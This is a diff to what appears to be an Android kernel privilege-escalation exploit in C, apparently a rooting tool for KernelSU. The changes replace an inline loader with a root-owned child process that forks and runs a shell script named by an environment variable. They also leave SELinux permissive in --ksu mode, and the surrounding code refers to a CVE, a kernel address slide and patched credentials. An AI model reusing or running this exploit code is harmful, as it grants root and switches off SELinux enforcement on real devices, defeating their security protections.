@@ -4170,9 +4170,9 @@ static int wait_child_main(void) {
                   (char *)NULL);
             _exit(3);
         } else if (c == 'K') {
-            const char *sv = getenv("CVE99491_SLIDE");
-            const char *syms = getenv("CVE99491_SYMS");
-            unsigned long long slide = sv ? strtoull(sv, NULL, 0) : 0;
+            /* 收尾边界：子进程已是 uid 0；链内不再装载任何模块，交给统一
+             * finalizer（EK_FINALIZE_SH）完成装载器分支、注册与 enforce 回写。 */
+            const char *fsh = getenv("EK_FINALIZE_SH");
             unsigned long long eff = 0;
             char ctx[64] = "";
             char rep[64];
@@ -4188,9 +4188,19 @@ static int wait_child_main(void) {
             }
             if (!strstr(ctx, SELINUX_SHELL) || selinux_enforce_now() != 0)
                 pre = 0;
-            if (pre)
-                rc = ksu_boot_inline(&g_prof, &g_ksu_feat, slide, syms) == 0
-                         ? 0 : -1;
+            if (pre && fsh && *fsh) {
+                pid_t fp = fork();
+                int fst = 0;
+
+                if (fp == 0) {
+                    execl("/system/bin/sh", "sh", fsh, (char *)NULL);
+                    _exit(127);
+                }
+                if (fp > 0) {
+                    while (waitpid(fp, &fst, 0) < 0 && errno == EINTR) {}
+                    rc = (WIFEXITED(fst) && WEXITSTATUS(fst) == 0) ? 0 : -1;
+                }
+            }
             snprintf(rep, sizeof(rep), "K %d %d\n", rc, errno);
             (void)!write(4, rep, strlen(rep));
             _exit(rc == 0 ? 0 : 1);
@@ -4797,9 +4807,9 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 PLOG("outq disarmed\n");
             }
 
-            /* 11-2. back to enforcing through selinuxfs.  sel_write_enforce
-             * runs its AVC check while enforcing is still 0 (permissive),
-             * then stores exactly 1, so the global state ends clean. */
+            /* 11-2. 普通 shell 模式才在本进程回写 enforcing；--ksu 收尾模式
+             * 保持 permissive 交给统一 finalizer 写回并复验。 */
+            if (!ksu_mode) {
             fd = open("/sys/fs/selinux/enforce", O_WRONLY | O_CLOEXEC);
             if (fd >= 0) {
                 (void)!write(fd, "1", 1);
@@ -4809,6 +4819,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             PLOG("enforce=%d\n", selinux_enforce_now());
             if (selinux_enforce_now() == 0)
                 abort_armed_and_park("enforce restore failed");
+            }
         }
 
         /* 12. Armed holder.  It keeps the anchor/pad descriptors (and
@@ -4909,12 +4920,10 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                     return 1;
                 }
             }
-            kret = ksu_boot_inline(&g_prof, &g_ksu_feat, slide, syms_path);
-            if (kret == 0) {
-                printf("[+] ksu ready\n");
-                return 0;
-            }
-            printf("[-] ksu failed\n");
+            /* 链内装载器已移除：只有统一 finalizer 成功才算完成。 */
+            (void)kret;
+            (void)syms_path;
+            printf("[-] ksu: finalizer missing\n");
             return 1;
         }
 
@@ -5199,9 +5208,8 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
             int status = 0;
             int ready = 0;
 
-            /* Inline loader: the wait child materialises cap_effective from
-             * the patched permitted set and calls ksu_boot_inline itself. */
-            printf("[+] waking the inline ksu loader (slide=%#llx)\n", slide);
+            /* 统一收尾：唤醒 uid 0 的等待子进程，由它 fork/exec EK_FINALIZE_SH。 */
+            printf("[+] waking the finalizer child (slide=%#llx)\n", slide);
             (void)!write(go, "K", 1);
             if (read_line_timeout(st, rep, sizeof rep, 180000) <= 0)
                 fprintf(stderr, "[-] no loader report\n");
@@ -5213,10 +5221,10 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
             if (ready) {
                 printf("[+] ksu ready\n");
             } else {
-                printf("[-] ksu failed\n");
-                /* The wait child's inline loader restores Enforcing on its
-                 * own failure paths; if it died early, try here first. */
-                (void)restore_enforcing_try();
+                printf("[-] ksu: finalizer did not complete\n");
+                /* finalizer 失败时自行回写 enforce；只有子进程没回报告就死掉时才兜底。 */
+                if (rep[0] != 'K')
+                    (void)restore_enforcing_try();
             }
             {
                 pid_t h = fork();
@@ -5746,6 +5754,10 @@ int main(int argc, char **argv) {
             usage(stderr, argv[0]);
             return 2;
         }
+        if (ksu && mode != MODE_TRACEFS) {
+            printf("[-] ksu: only --mode=tracefs hands off to the unified finalizer\n");
+            return 2;
+        }
         if (cpu < 0 || cpu > 7) {
             fprintf(stderr, "[-] --cpu must be 0..7\n");
             return 2;
@@ -5897,8 +5909,10 @@ int main(int argc, char **argv) {
 
     if (internal == 1)
         return wait_child_main();
-    if (internal == 2)
-        return ksu_load_main(&g_prof);
+    if (internal == 2) {
+        printf("[-] ksu: internal inline loader has been removed\n");
+        return 1;
+    }
 
     setvbuf(stdout, NULL, _IONBF, 0);
     setvbuf(stderr, NULL, _IONBF, 0);
